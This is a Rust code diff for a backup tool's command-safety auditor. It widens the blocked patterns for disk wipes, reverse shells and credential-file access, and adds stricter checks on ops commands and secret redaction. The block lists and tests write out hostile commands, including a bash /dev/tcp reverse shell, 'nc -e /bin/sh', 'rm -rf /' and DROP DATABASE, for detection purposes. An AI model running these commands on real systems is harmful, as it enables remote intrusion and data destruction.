@@ -228,7 +228,8 @@ fn validate_script_arg(arg: &str) -> Result<()> {
     Ok(())
 }
 
-/// Static security audit blocking common destructive wipes, reverse shells, droppers, and privilege tampering.
+/// Static security audit blocking destructive wipes, batch deletion, reverse shells,
+/// droppers, disk formatters, firewall/SSH suicide, and privilege tampering.
 pub fn audit_dangerous_script(script: &str) -> Result<()> {
     let mut normalized_lines = Vec::new();
     for raw_line in script.lines() {
@@ -248,112 +249,270 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
     let joined = normalized_lines.join("\n");
 
     const BLOCKED_SUBSTRINGS: &[(&str, &str)] = &[
-        ("--no-preserve-root", "blocked destructive root deletion (`--no-preserve-root`)"),
-        ("mkfs.", "blocked filesystem format command (`mkfs`)"),
-        ("wipefs", "blocked disk wipe command (`wipefs`)"),
-        ("dd if=", "blocked raw block write command (`dd if=`)"),
-        (":(){", "blocked fork bomb pattern"),
-        ("/dev/tcp/", "blocked reverse shell network redirection (`/dev/tcp/`)"),
-        ("/dev/udp/", "blocked reverse shell network redirection (`/dev/udp/`)"),
-        ("bash -i >&", "blocked interactive reverse shell (`bash -i >&`)"),
-        ("sh -i >&", "blocked interactive reverse shell (`sh -i >&`)"),
-        ("nc -e", "blocked netcat remote shell (`nc -e`)"),
-        ("ncat -e", "blocked ncat remote shell (`ncat -e`)"),
-        ("socat exec", "blocked socat remote shell (`socat exec`)"),
-        ("authorized_keys", "blocked SSH key persistence tampering (`authorized_keys`)"),
-        ("/etc/shadow", "blocked sensitive credential file access (`/etc/shadow`)"),
-        ("/etc/passwd", "blocked system account file tampering (`/etc/passwd`)"),
-        ("/etc/sudoers", "blocked sudoers privilege tampering (`/etc/sudoers`)"),
-        ("visudo", "blocked sudoers tampering (`visudo`)"),
-        ("iptables -f", "blocked firewall flush (`iptables -F`)"),
-        ("ufw disable", "blocked firewall disable (`ufw disable`)"),
-        ("systemctl stop firewalld", "blocked firewall stop"),
+        ("--no-preserve-root", "禁止使用 `--no-preserve-root` 破坏根目录"),
+        ("mkfs.", "禁止执行磁盘格式化命令 (`mkfs`)"),
+        ("wipefs", "禁止擦除磁盘文件系统签名 (`wipefs`)"),
+        ("blkdiscard", "禁止擦除块设备 (`blkdiscard`)"),
+        ("hdparm --security-erase", "禁止磁盘安全擦除 (`hdparm`)"),
+        ("dd if=", "禁止执行底层块读写命令 (`dd if=`)"),
+        ("dd of=/dev/", "禁止直接覆写块设备 (`dd of=/dev/`)"),
+        ("> /dev/sd", "禁止直接覆写磁盘设备 (`/dev/sd*`)"),
+        (">/dev/sd", "禁止直接覆写磁盘设备 (`/dev/sd*`)"),
+        ("> /dev/nvme", "禁止直接覆写磁盘设备 (`/dev/nvme*`)"),
+        (">/dev/nvme", "禁止直接覆写磁盘设备 (`/dev/nvme*`)"),
+        ("> /dev/vd", "禁止直接覆写磁盘设备 (`/dev/vd*`)"),
+        (">/dev/vd", "禁止直接覆写磁盘设备 (`/dev/vd*`)"),
+        (":(){", "禁止执行 Fork 炸弹"),
+        ("/dev/tcp/", "禁止反弹 Shell 网络重定向 (`/dev/tcp/`)"),
+        ("/dev/udp/", "禁止反弹 Shell 网络重定向 (`/dev/udp/`)"),
+        ("bash -i >&", "禁止交互式反弹 Shell (`bash -i >&`)"),
+        ("sh -i >&", "禁止交互式反弹 Shell (`sh -i >&`)"),
+        ("nc -e", "禁止 Netcat 远程 Shell (`nc -e`)"),
+        ("ncat -e", "禁止 Ncat 远程 Shell (`ncat -e`)"),
+        ("socat exec", "禁止 Socat 远程 Shell (`socat exec`)"),
+        ("authorized_keys", "禁止篡改 SSH 授权公钥 (`authorized_keys`)"),
+        ("/etc/shadow", "禁止访问系统密码哈希文件 (`/etc/shadow`)"),
+        ("/etc/gshadow", "禁止访问系统组密码文件 (`/etc/gshadow`)"),
+        ("/etc/passwd", "禁止篡改系统账号文件 (`/etc/passwd`)"),
+        ("/etc/sudoers", "禁止篡改 sudo 提权配置 (`/etc/sudoers`)"),
+        ("visudo", "禁止篡改 sudo 配置 (`visudo`)"),
+        ("iptables -f", "禁止清空防火墙规则 (`iptables -F`)"),
+        ("iptables --flush", "禁止清空防火墙规则 (`iptables --flush`)"),
+        ("iptables -x", "禁止删除防火墙链 (`iptables -X`)"),
+        ("nft flush ruleset", "禁止清空 nftables 规则集"),
+        ("ufw disable", "禁止关闭 UFW 防火墙 (`ufw disable`)"),
+        ("ufw reset", "禁止重置 UFW 防火墙 (`ufw reset`)"),
+        ("systemctl stop firewalld", "禁止停止系统防火墙 (`firewalld`)"),
+        ("systemctl stop sshd", "禁止停止 SSH 服务导致失联 (`sshd`)"),
+        ("systemctl stop ssh ", "禁止停止 SSH 服务导致失联 (`ssh`)"),
+        ("systemctl disable sshd", "禁止禁用 SSH 服务 (`sshd`)"),
+        ("service sshd stop", "禁止停止 SSH 服务 (`sshd`)"),
+        ("service ssh stop", "禁止停止 SSH 服务 (`ssh`)"),
+        ("docker system prune", "禁止批量清空 Docker 全部镜像/容器/卷 (`docker system prune`)"),
+        ("docker volume prune", "禁止批量清空 Docker 数据卷 (`docker volume prune`)"),
+        ("docker container prune", "禁止批量清除 Docker 容器 (`docker container prune`)"),
+        ("shutil.rmtree", "禁止通过 Python 一行脚本批量递归删除 (`shutil.rmtree`)"),
+        ("fileutils.rm_rf", "禁止通过 Ruby 批量递归删除 (`FileUtils.rm_rf`)"),
+        ("fs.rmsync", "禁止通过 Node.js 批量删除 (`fs.rmSync`)"),
+        ("rimraf", "禁止执行批量删除工具 (`rimraf`)"),
+        ("drop database", "禁止直接删除数据库 (`DROP DATABASE`)"),
+        ("drop schema", "禁止直接删除数据库 Schema (`DROP SCHEMA`)"),
+        ("truncate table", "禁止直接清空数据表 (`TRUNCATE TABLE`)"),
+        ("flushall", "禁止清空全部 Redis 数据 (`FLUSHALL`)"),
+        ("flushdb", "禁止清空 Redis 当前库 (`FLUSHDB`)"),
     ];
 
     for (needle, reason) in BLOCKED_SUBSTRINGS {
         if joined.contains(needle) {
             return Err(MavltBackupError::Security(format!(
-                "安全策略已拦截危险脚本：{reason}"
+                "安全策略已拦截高危命令：{reason}"
             )));
         }
     }
 
-    // Token- and boundary-aware command checks (avoid false positives on safe paths like `rm -rf /tmp/stage`
-    // or `/var/backups/reboot-service/dump.sql` while catching destructive targets & host control commands).
+    // Token- and boundary-aware command checks across all shell segments (including $(...) and `...`).
     for line in &normalized_lines {
         for segment in split_shell_segments(line) {
             let tokens: Vec<&str> = segment.split_whitespace().collect();
             if tokens.is_empty() {
                 continue;
             }
-            let cmd_idx = if matches!(tokens[0], "sudo" | "doas" | "exec" | "command") {
-                1
-            } else {
-                0
-            };
-            let Some(&cmd) = tokens.get(cmd_idx) else {
+            let Some((cmd, args)) = extract_effective_command(&tokens) else {
                 continue;
             };
-            let args = &tokens[cmd_idx + 1..];
 
             if matches!(cmd, "reboot" | "poweroff" | "shutdown" | "halt") {
                 return Err(MavltBackupError::Security(format!(
-                    "安全策略已拦截危险脚本：blocked host power/reboot command (`{cmd}`)"
+                    "安全策略已拦截高危命令：禁止关机或重启主机 (`{cmd}`)"
                 )));
             }
-            if cmd == "init" && matches!(args.first().copied(), Some("0" | "6")) {
-                return Err(MavltBackupError::Security(
-                    "安全策略已拦截危险脚本：blocked host halt/reboot command (`init 0/6`)".into(),
-                ));
-            }
-            if matches!(cmd, "useradd" | "usermod" | "userdel" | "passwd") {
-                return Err(MavltBackupError::Security(format!(
-                    "安全策略已拦截危险脚本：blocked system account tampering (`{cmd}`)"
-                )));
-            }
-            if cmd == "chmod"
-                && args.iter().any(|a| *a == "777" || *a == "0777")
-                && args
-                    .iter()
-                    .any(|a| is_critical_root_target(a))
+            if matches!(cmd, "init" | "telinit")
+                && matches!(args.first().copied(), Some("0" | "6"))
             {
                 return Err(MavltBackupError::Security(
-                    "安全策略已拦截危险脚本：blocked dangerous root permission change (`chmod 777 /`)".into(),
+                    "安全策略已拦截高危命令：禁止关机或重启主机 (`init 0/6`)".into(),
+                ));
+            }
+            if cmd == "systemctl"
+                && args
+                    .iter()
+                    .any(|a| matches!(*a, "poweroff" | "reboot" | "halt" | "emergency" | "rescue"))
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止通过 systemctl 关机/重启或进入救援模式".into(),
+                ));
+            }
+            if matches!(cmd, "useradd" | "usermod" | "userdel" | "passwd" | "chpasswd") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截高危命令：禁止修改系统账号与口令 (`{cmd}`)"
+                )));
+            }
+            if matches!(cmd, "fdisk" | "parted" | "sfdisk" | "mkfs" | "mke2fs" | "mkswap") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截高危命令：禁止磁盘分区或格式化 (`{cmd}`)"
+                )));
+            }
+            if matches!(cmd, "shred" | "srm" | "wipe") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截高危命令：禁止粉碎或擦除文件 (`{cmd}`)"
+                )));
+            }
+            if cmd == "eval" {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止使用 `eval` 动态绕过执行".into(),
+                ));
+            }
+            if matches!(cmd, "killall" | "pkill") && args.iter().any(|a| *a == "-9" || *a == "-kill") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截高危命令：禁止批量强杀进程 (`{cmd} -9`)"
+                )));
+            }
+            if cmd == "kill"
+                && args.iter().any(|a| *a == "-1" || *a == "1")
+                && args.iter().any(|a| *a == "-9" || *a == "-kill" || *a == "-sigkill")
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止强杀全部进程或 init 进程 (`kill -9 -1/1`)".into(),
+                ));
+            }
+            if cmd == "find" {
+                let has_delete = args.contains(&"-delete");
+                let has_exec_rm = args.windows(2).any(|w| {
+                    matches!(w[0], "-exec" | "-execdir" | "-ok" | "-okdir")
+                        && matches!(
+                            normalize_cmd_name(w[1]),
+                            "rm" | "unlink" | "shred" | "rmdir" | "truncate"
+                        )
+                });
+                if has_delete || has_exec_rm {
+                    return Err(MavltBackupError::Security(
+                        "安全策略已拦截高危命令：禁止通过 `find -delete / -exec rm` 批量删除文件".into(),
+                    ));
+                }
+            }
+            if cmd == "xargs" {
+                let runs_destructive = args.iter().any(|a| {
+                    matches!(
+                        normalize_cmd_name(a),
+                        "rm" | "unlink" | "shred" | "rmdir" | "truncate"
+                    )
+                });
+                if runs_destructive {
+                    return Err(MavltBackupError::Security(
+                        "安全策略已拦截高危命令：禁止通过 `xargs rm/unlink/shred` 批量删除文件".into(),
+                    ));
+                }
+            }
+            if cmd == "rsync"
+                && args.iter().any(|a| {
+                    *a == "--delete"
+                        || a.starts_with("--delete-")
+                        || *a == "--remove-source-files"
+                })
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止执行带 `--delete` 的 `rsync` 覆盖清空".into(),
+                ));
+            }
+            if cmd == "git"
+                && (args.windows(2).any(|w| w[0] == "clean" && w[1].starts_with('-') && w[1].contains('f'))
+                    || args.windows(2).any(|w| w[0] == "reset" && w[1] == "--hard"))
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止执行 `git clean -f / git reset --hard` 批量清除工作区".into(),
+                ));
+            }
+            if cmd == "docker"
+                && args.first().copied().map(|a| matches!(a, "rm" | "rmi")).unwrap_or(false)
+                && (args.iter().any(|a| a.contains('$') || *a == "-f" || *a == "--force")
+                    && args.len() >= 3)
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止批量强制删除 Docker 容器或镜像".into(),
+                ));
+            }
+            if cmd == "kubectl" && args.first().copied() == Some("delete") {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止通过命令面板执行 `kubectl delete`".into(),
+                ));
+            }
+            if cmd == "chmod"
+                && args
+                    .iter()
+                    .any(|a| matches!(*a, "777" | "0777" | "000" | "0000" | "a-rwx"))
+                && args.iter().any(|a| is_critical_root_target(a))
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止修改关键系统目录权限 (`chmod 777/000 /`)".into(),
+                ));
+            }
+            if cmd == "chown"
+                && args.iter().any(|a| *a == "-r" || *a == "--recursive")
+                && args.iter().any(|a| is_critical_root_target(a))
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止递归篡改关键系统目录属主 (`chown -R`)".into(),
+                ));
+            }
+            if cmd == "mv" && args.iter().any(|a| is_critical_root_target(a)) {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截高危命令：禁止移动关键系统目录 (`mv`)".into(),
                 ));
             }
             if cmd == "rm" {
                 let mut recursive = false;
+                let mut force = false;
                 let mut targets = Vec::new();
                 for a in args {
                     if a.starts_with("--") {
                         if *a == "--recursive" {
                             recursive = true;
+                        } else if *a == "--force" {
+                            force = true;
                         }
                     } else if a.starts_with('-') && a.len() > 1 {
                         if a.contains('r') {
                             recursive = true;
                         }
+                        if a.contains('f') {
+                            force = true;
+                        }
                     } else {
                         targets.push(*a);
                     }
                 }
+                if targets.iter().any(|t| is_wildcard_or_mass_delete_target(t)) {
+                    return Err(MavltBackupError::Security(
+                        "安全策略已拦截高危命令：禁止使用通配符或相对路径执行批量删除 (`rm *` / `rm -rf .`)".into(),
+                    ));
+                }
                 if recursive && targets.iter().any(|t| is_critical_root_target(t)) {
                     return Err(MavltBackupError::Security(
-                        "安全策略已拦截危险脚本：blocked destructive root/system deletion (`rm -rf /`)".into(),
+                        "安全策略已拦截高危命令：禁止递归删除根目录或关键系统目录 (`rm -rf /`)".into(),
+                    ));
+                }
+                // Allow a single narrow staging dir cleanup strictly inside `/tmp/<subdir>` in backup scripts,
+                // but block multi-target `rm -rf a b` batch wipes everywhere.
+                if (recursive || force) && targets.len() > 1 {
+                    return Err(MavltBackupError::Security(
+                        "安全策略已拦截高危命令：禁止单条 `rm` 命令同时批量删除多个目标".into(),
                     ));
                 }
             }
         }
     }
 
-    // Block download-and-execute dropper pipes (curl/wget/base64 piped into sh/bash/python)
+    // Block download-and-execute dropper pipes (curl/wget/base64 piped into sh/bash/python/perl/ruby/php)
     for line in &normalized_lines {
         let has_dl = line.contains("curl ") || line.contains("wget ");
         let pipes_to_shell = line.contains("| sh")
             || line.contains("| bash")
             || line.contains("|sh")
             || line.contains("|bash")
-            || line.contains("| python");
+            || line.contains("| python")
+            || line.contains("| perl")
+            || line.contains("| ruby")
+            || line.contains("| php");
         if has_dl && pipes_to_shell {
             return Err(MavltBackupError::Security(
                 "安全策略已拦截高危远端下载执行管道（curl/wget | sh）".into(),
@@ -369,11 +528,153 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
     Ok(())
 }
 
+/// Stricter interactive guard for Server Ops custom diagnostic commands:
+/// blocks ALL destructive file deletion/truncation/clobbering commands in addition to `audit_dangerous_script`.
+pub fn audit_dangerous_ops_command(cmd_line: &str) -> Result<()> {
+    audit_dangerous_script(cmd_line)?;
+
+    for raw_line in cmd_line.lines() {
+        let trimmed = raw_line.trim();
+        if trimmed.is_empty() || trimmed.starts_with('#') {
+            continue;
+        }
+        let compact: String = trimmed
+            .split_whitespace()
+            .collect::<Vec<_>>()
+            .join(" ")
+            .to_ascii_lowercase();
+
+        // Block shell truncation redirects against absolute paths (`:> /var/...`, `> /etc/...`)
+        // while still allowing harmless stderr/null redirects like `2>/dev/null` or `2>&1`.
+        if has_dangerous_file_clobber_redirect(&compact) {
+            return Err(MavltBackupError::Security(
+                "安全策略已拦截：运维命令框禁止使用重定向覆写或清空服务器文件（修改配置请使用「配置文件」安全编辑器）".into(),
+            ));
+        }
+
+        for segment in split_shell_segments(&compact) {
+            let tokens: Vec<&str> = segment.split_whitespace().collect();
+            if tokens.is_empty() {
+                continue;
+            }
+            let Some((cmd, _args)) = extract_effective_command(&tokens) else {
+                continue;
+            };
+            if matches!(
+                cmd,
+                "rm" | "rmdir" | "unlink" | "shred" | "srm" | "wipe" | "truncate" | "dd"
+            ) {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截：运维命令框禁止执行删除/清空类命令 (`{cmd}`)。如需删除单个文件请前往「文件管理」开启删除锁并经二次验证后操作"
+                )));
+            }
+        }
+    }
+    Ok(())
+}
+
+fn normalize_cmd_name(raw: &str) -> &str {
+    let trimmed = raw.trim_matches(['"', '\'', '\\']);
+    trimmed.rsplit('/').next().unwrap_or(trimmed)
+}
+
+fn extract_effective_command<'a>(tokens: &'a [&'a str]) -> Option<(&'a str, &'a [&'a str])> {
+    let mut i = 0;
+    while i < tokens.len() {
+        let base = normalize_cmd_name(tokens[i]);
+        match base {
+            "sudo" | "doas" | "exec" | "command" | "nohup" | "nice" | "ionice" | "env"
+            | "busybox" | "time" => {
+                i += 1;
+                while i < tokens.len()
+                    && (tokens[i].starts_with('-') || tokens[i].contains('='))
+                {
+                    i += 1;
+                }
+            }
+            "timeout" => {
+                i += 1;
+                while i < tokens.len() && tokens[i].starts_with('-') {
+                    i += 1;
+                }
+                // skip duration arg
+                if i < tokens.len() {
+                    i += 1;
+                }
+            }
+            _ => {
+                // skip leading VAR=val assignments
+                if tokens[i].contains('=') && !tokens[i].starts_with('-') {
+                    i += 1;
+                    continue;
+                }
+                return Some((base, &tokens[i + 1..]));
+            }
+        }
+    }
+    None
+}
+
+fn has_dangerous_file_clobber_redirect(compact_line: &str) -> bool {
+    let bytes = compact_line.as_bytes();
+    let mut idx = 0;
+    while idx < bytes.len() {
+        if bytes[idx] == b'>' {
+            // Skip `>>` check? No, even `>> /etc/...` or `> /var/...` shouldn't write arbitrary system files in read-only ops bar;
+            // allow `2>&1`, `>&2`, and `>/dev/null` / `2>/dev/null` / `>/dev/stderr`.
+            let mut j = idx + 1;
+            if j < bytes.len() && bytes[j] == b'>' {
+                j += 1;
+            }
+            if j < bytes.len() && bytes[j] == b'&' {
+                idx = j + 1;
+                continue;
+            }
+            while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                j += 1;
+            }
+            let rest = &compact_line[j..];
+            let target = rest
+                .split_whitespace()
+                .next()
+                .unwrap_or("")
+                .trim_matches(['"', '\'', ';', ')']);
+            if !target.is_empty()
+                && !matches!(target, "/dev/null" | "/dev/stderr" | "/dev/stdout")
+                && (target.starts_with('/') || target.starts_with('~') || target.contains('*'))
+            {
+                return true;
+            }
+        }
+        idx += 1;
+    }
+    false
+}
+
 fn split_shell_segments(line: &str) -> Vec<&str> {
-    line.split([';', '|', '&'])
+    line.split([';', '|', '&', '`', '(', ')'])
         .map(str::trim)
         .filter(|s| !s.is_empty())
         .collect()
+}
+
+fn is_wildcard_or_mass_delete_target(raw: &str) -> bool {
+    let cleaned = raw.trim_matches(['"', '\'']);
+    if cleaned.is_empty() {
+        return false;
+    }
+    if matches!(cleaned, "." | "./" | ".." | "../" | "*" | ".*" | "./*" | "../*" | "/*") {
+        return true;
+    }
+    // Any glob wildcard (`*`, `?`, `[`) in `rm` target (e.g. `rm -rf /data/*`, `rm -f *.sql`)
+    if cleaned.contains('*') || cleaned.contains('?') {
+        return true;
+    }
+    // Shell variable expansion like `$DIR`, `${DIR}` in `rm` target risks wiping `/` when unset
+    if cleaned.starts_with('$') {
+        return true;
+    }
+    false
 }
 
 fn is_critical_root_target(raw: &str) -> bool {
@@ -390,17 +691,24 @@ fn is_critical_root_target(raw: &str) -> bool {
         "" | "~"
             | "/bin"
             | "/boot"
+            | "/data"
             | "/dev"
             | "/etc"
             | "/home"
             | "/lib"
             | "/lib64"
+            | "/opt"
             | "/proc"
             | "/root"
+            | "/run"
             | "/sbin"
+            | "/srv"
             | "/sys"
             | "/usr"
             | "/var"
+            | "/var/lib"
+            | "/var/log"
+            | "/var/www"
     )
 }
 
@@ -526,37 +834,77 @@ pub fn script_fingerprint_sha256(pre: &PreExecConfig) -> String {
     hex::encode(h.finalize())
 }
 
-/// Redacts inline database/service passwords from captured stdout/stderr before logging.
+fn redact_token(token: &str) -> Option<String> {
+    let clean = token.trim_matches(['"', '\'', ';', ',']);
+    let lower = clean.to_ascii_lowercase();
+    if lower.starts_with("--password=") {
+        return Some("--password=[REDACTED]".to_string());
+    }
+    if lower.starts_with("mysql_pwd=") {
+        return Some("MYSQL_PWD=[REDACTED]".to_string());
+    }
+    if lower.starts_with("pgpassword=") {
+        return Some("PGPASSWORD=[REDACTED]".to_string());
+    }
+    if clean.starts_with("-p=") && clean.len() > 3 {
+        return Some("-p=[REDACTED]".to_string());
+    }
+    if clean.starts_with("-p")
+        && clean.len() > 2
+        && !clean.starts_with("-p=")
+        && !matches!(clean, "-path" | "-print" | "-print0" | "-prune")
+    {
+        return Some("-p[REDACTED]".to_string());
+    }
+    if let Some((key, val)) = clean.split_once('=') {
+        if !val.is_empty() {
+            let key_low = key.to_ascii_lowercase();
+            let last_seg = key_low
+                .rsplit(['.', '_', '-', '/'])
+                .next()
+                .unwrap_or(&key_low);
+            let is_secret_key = matches!(
+                last_seg,
+                "password" | "passwd" | "passphrase" | "secret" | "token" | "apikey" | "pwd"
+            ) || key_low.ends_with("api_key")
+                || key_low.ends_with("access_key")
+                || key_low.ends_with("secret_key")
+                || key_low.ends_with("private_key")
+                || key_low.ends_with("client_secret");
+            if is_secret_key {
+                return Some(format!("{key}=[REDACTED]"));
+            }
+        }
+    }
+    None
+}
+
+/// Redacts inline database/service/JVM passwords & tokens from captured stdout/stderr while preserving indentation.
 pub fn redact_exec_output(raw: &str) -> String {
-    raw.lines()
-        .map(|line| {
-            line.split_whitespace()
-                .map(|token| {
-                    let clean = token.trim_matches(['"', '\'', ';']);
-                    let lower = clean.to_ascii_lowercase();
-                    if lower.starts_with("--password=") {
-                        "--password=[REDACTED]".to_string()
-                    } else if lower.starts_with("mysql_pwd=") {
-                        "MYSQL_PWD=[REDACTED]".to_string()
-                    } else if lower.starts_with("pgpassword=") {
-                        "PGPASSWORD=[REDACTED]".to_string()
-                    } else if clean.starts_with("-p=") && clean.len() > 3 {
-                        "-p=[REDACTED]".to_string()
-                    } else if clean.starts_with("-p")
-                        && clean.len() > 2
-                        && !clean.starts_with("-p=")
-                        && !matches!(clean, "-path" | "-print" | "-print0" | "-prune")
-                    {
-                        "-p[REDACTED]".to_string()
-                    } else {
-                        token.to_string()
-                    }
-                })
-                .collect::<Vec<_>>()
-                .join(" ")
-        })
-        .collect::<Vec<_>>()
-        .join("\n")
+    let mut out = String::with_capacity(raw.len());
+    let bytes = raw.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i].is_ascii_whitespace() {
+            let start = i;
+            while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+                i += 1;
+            }
+            out.push_str(&raw[start..i]);
+        } else {
+            let start = i;
+            while i < bytes.len() && !bytes[i].is_ascii_whitespace() {
+                i += 1;
+            }
+            let token = &raw[start..i];
+            if let Some(redacted) = redact_token(token) {
+                out.push_str(&redacted);
+            } else {
+                out.push_str(token);
+            }
+        }
+    }
+    out
 }
 
 #[cfg(test)]
@@ -657,9 +1005,25 @@ mod tests {
             "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
             "rm -rf /",
             "rm -rf /etc",
+            "rm -rf /opt/*",
+            "rm -rf *",
+            "rm -rf .",
+            "rm -rf /a /b",
+            "/bin/rm -rf /var",
+            "\\rm -rf /data",
+            "find /opt -name '*.log' -delete",
+            "find /var -type f -exec rm -f {} +",
+            "ls /opt | xargs rm -rf",
+            "rsync -av --delete /empty/ /opt/app/",
+            "shred -u /var/data/a.db",
+            "docker system prune -af",
+            "python3 -c 'import shutil; shutil.rmtree(\"/opt\")'",
             "sudo reboot",
+            "systemctl stop sshd",
             "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys",
             "nc -e /bin/sh 1.2.3.4 9001",
+            "redis-cli FLUSHALL",
+            "mysql -e 'DROP DATABASE prod'",
         ] {
             let pre = PreExecConfig {
                 enabled: true,
@@ -671,17 +1035,49 @@ mod tests {
         }
 
         assert!(validate_pre_exec(&safe_mysqldump, &sec).is_ok());
+
+        // Interactive Ops command guard is even stricter: blocks ANY rm/truncate/clobber while allowing safe inspection
+        for bad_ops in [
+            "rm -f /tmp/test.log",
+            "rm -rf /tmp/foo",
+            "timeout 5 /usr/bin/rm -rf /var/log/app",
+            "truncate -s 0 /var/log/nginx/access.log",
+            ":> /etc/nginx/nginx.conf",
+            "echo hacked > /etc/hosts",
+            "unlink /opt/app/config.yml",
+        ] {
+            assert!(
+                audit_dangerous_ops_command(bad_ops).is_err(),
+                "ops guard must block: {bad_ops}"
+            );
+        }
+        for safe_ops in [
+            "uptime",
+            "ps aux | grep java | head -n 20",
+            "ss -tan | awk 'NR>1 {c[$1]++} END {for(k in c) print k, c[k]}'",
+            "tail -n 40 /var/log/nginx/error.log 2>&1",
+            "nginx -t 2>&1",
+            "(dmesg -T 2>/dev/null || dmesg) | tail -n 30",
+        ] {
+            assert!(
+                audit_dangerous_ops_command(safe_ops).is_ok(),
+                "ops guard must allow safe diagnostic: {safe_ops}"
+            );
+        }
     }
 
     #[test]
     fn test_redact_exec_output_masks_passwords() {
-        let s = "mysqldump -uroot -pSuperSecret123 -p=EqualSecret --password=\"OtherSecret\"\tMYSQL_PWD='ThirdSecret' ok";
+        let s = "mysqldump -uroot -pSuperSecret123 -p=EqualSecret --password=\"OtherSecret\"\tMYSQL_PWD='ThirdSecret' -Dspring.datasource.password=JvmPass99 --jwt.secret=JwtTok88 ok\n\tat com.example.App.main(App.java:12)";
         let r = redact_exec_output(s);
         assert!(!r.contains("SuperSecret123"));
         assert!(!r.contains("EqualSecret"));
         assert!(!r.contains("OtherSecret"));
         assert!(!r.contains("ThirdSecret"));
+        assert!(!r.contains("JvmPass99"));
+        assert!(!r.contains("JwtTok88"));
         assert!(r.contains("[REDACTED]"));
+        assert!(r.contains("\n\tat com.example.App.main(App.java:12)"));
     }
 
     #[test]
